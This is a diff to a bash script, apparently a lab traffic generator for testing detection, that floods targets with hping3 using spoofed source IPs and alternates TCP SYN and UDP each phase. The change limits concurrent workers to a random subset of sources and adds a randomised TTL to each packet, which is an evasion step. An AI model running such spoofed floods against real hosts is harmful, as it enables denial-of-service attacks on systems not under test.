@@ -3,6 +3,12 @@
 # between TCP SYN and UDP every phase. Rate and source spread stay flat, so
 # only proto_ratio changes.
 #
+# One process per source per phase used to mean 120 concurrent hping3
+# processes every phase; found 2026-12-09 that this overwhelms the lab
+# attacker VM's 2 vCPUs (same root cause as low_and_slow/attack_mp). Each
+# phase now uses a fresh random subset of WORKER_COUNT sources instead of
+# the whole pool.
+#
 # Usage: sudo ./proto_shift [targets_file] [source_ips_file] [duration_s] [phase_s]
 
 set -e
@@ -10,20 +16,24 @@ TARGETS_FILE="${1:-/tmp/targets.txt}"
 SOURCES_FILE="${2:-/tmp/source_ips.txt}"
 DURATION="${3:-300}"
 PHASE="${4:-60}"
+WORKER_COUNT=20
 
 mapfile -t TARGETS < "$TARGETS_FILE"
-mapfile -t SOURCES < "$SOURCES_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
 END=$((SECONDS + DURATION))
 MODES=("-S" "--udp")
 m=0
 
 while [[ $SECONDS -lt $END ]]; do
     flag="${MODES[$((m % ${#MODES[@]}))]}"
+    mapfile -t SOURCES < <(printf '%s\n' "${ALL_SOURCES[@]}" | shuf -n "$WORKER_COUNT")
+    [[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
     PIDS=()
     i=0
     for src in "${SOURCES[@]}"; do
         target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
-        timeout "$PHASE" hping3 $flag -p "${target##*:}" -a "$src" -i u3000 \
+        ttl=$(( RANDOM % 64 + 40 ))
+        timeout "$PHASE" hping3 $flag -p "${target##*:}" -a "$src" --ttl "$ttl" -i u3000 \
             "${target%%:*}" >/dev/null 2>&1 &
         PIDS+=($!)
         i=$((i + 1))
